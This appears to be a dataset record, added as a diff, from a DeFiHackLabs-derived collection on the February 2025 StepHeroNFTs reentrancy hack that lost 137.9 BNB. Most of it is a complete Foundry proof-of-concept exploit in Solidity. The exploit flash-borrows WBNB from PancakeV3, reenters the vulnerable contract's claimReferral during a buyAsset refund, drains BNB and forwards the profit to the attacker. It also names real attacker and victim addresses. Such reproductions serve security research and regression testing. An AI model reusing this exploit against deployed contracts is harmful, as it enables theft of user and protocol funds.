@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20250221_stepheronfts",
+  "slug": "stepheronfts_swc107reentranc",
+  "vuln_type": "SWC-107-Reentrancy",
+  "protocol_name": "StepHeroNFTs",
+  "attack_date": "2025-02-21",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "StepHeroNFTs - Reentrancy On Sell NFT - Lost: 137.9 BNB - Lost: 137.9 BNB",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.13;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 137.9 BNB\n// Original Attacker : https://bscscan.com/address/0xFb1cc1548D039f14b02cfF9aE86757Edd2CDB8A5\n// Attack Contract(Init) : https://bscscan.com/address/0xd4c80700ca911d5d3026a595e12aa4174f4cacb3\n// Attack Contract(Main) : https://bscscan.com/address/0xb4c32404de3367ca94385ac5b952a7a84b5bdf76\n// Attack Contract(Buyer) : https://bscscan.com/address/0x8f327e60fb2a7928c879c135453bd2b4ed6b0fe9\n// Vulnerable Contract : https://bscscan.com/address/0x9823E10A0bF6F64F59964bE1A7f83090bf5728aB\n// Attack Tx : https://bscscan.com/tx/0xef386a69ca6a147c374258a1bf40221b0b6bd9bc449a7016dbe5240644581877\n// @POC Author : [rotcivegaf](https://twitter.com/rotcivegaf)\n\n// Contracts involved\naddress constant pancakeV3Pool = 0x172fcD41E0913e95784454622d1c3724f546f849;\naddress constant wbnb = 0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c;\n\naddress constant stepHeroNFTs = 0x9823E10A0bF6F64F59964bE1A7f83090bf5728aB;\n\ncontract StepHeroNFTs_exp is Test {\n    address attacker = makeAddr(\"attacker\");\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 46843424 - 1);\n    }\n\n    function testPoC() public {\n        vm.startPrank(attacker);\n\n        new AttackerC(attacker);\n\n        emit log_named_decimal_uint(\"Profit in BNB\", attacker.balance, 18);\n    }\n}\n\ncontract AttackerC {\n    constructor (address to) {\n        AttackerC1 attC1 = new AttackerC1();\n        \n        attC1.attack(to);\n    }\n}\n\ncontract AttackerC1 {\n    function attack(address to) external {\n        Uni_Pair_V3(pancakeV3Pool).flash(\n            address(this),\n            0,\n            1000 ether,\n            abi.encode(to)\n        );\n    }\n\n    function pancakeV3FlashCallback(\n        uint256 fee0,\n        uint256 fee1,\n        bytes calldata data\n    ) external {\n        uint256 loanAmount = IERC20(wbnb).balanceOf(address(this));\n        WETH(wbnb).withdraw(loanAmount);\n\n        stepHeroNFTs.call(abi.encodeWithSelector(\n            bytes4(0xded4de3a), // ???\n            address(this),\n            2008, // id\n            6, // amount\n            6, // amount\n            loanAmount,\n            bytes32(0), // ???\n            block.timestamp, // expiry???\n            18766392275824 // ???\n        ));\n        \n        AttackerC2 attC2 = new AttackerC2();\n\n        attC2.attack{value: loanAmount}();\n\n        StepHeroNFTs(stepHeroNFTs).claimReferral(address(0));     \n\n        IWETH(payable(wbnb)).deposit{value: loanAmount + fee1}();\n\n        IERC20(wbnb).transfer(pancakeV3Pool, loanAmount + fee1);\n\n        (address to) = abi.decode(data, (address));\n        payable(to).transfer(address(this).balance);\n    }\n\n    function safeTransferFrom(address from, address to, uint256 id, uint256 amount, bytes memory data) external {}\n\n    receive() external payable {\n        if (msg.sender == stepHeroNFTs && msg.value == 3 ether) {\n            try StepHeroNFTs(stepHeroNFTs).claimReferral(address(0)) {\n            } catch {\n                return;\n            }\n        }\n    }\n}\n\ncontract AttackerC2 {\n    function attack() external payable {\n        StepHeroNFTs(stepHeroNFTs).buyAsset{value: 1000 ether}(81122, 1, msg.sender);\n    }\n}\n\ninterface StepHeroNFTs {\n    function buyAsset(uint256 _id, uint256 amount, address tokenBuyer) external payable;\n    function claimReferral(address) external;\n}",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2025-02/StepHeroNFTs_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "137.9 BNB"
+  }
+}
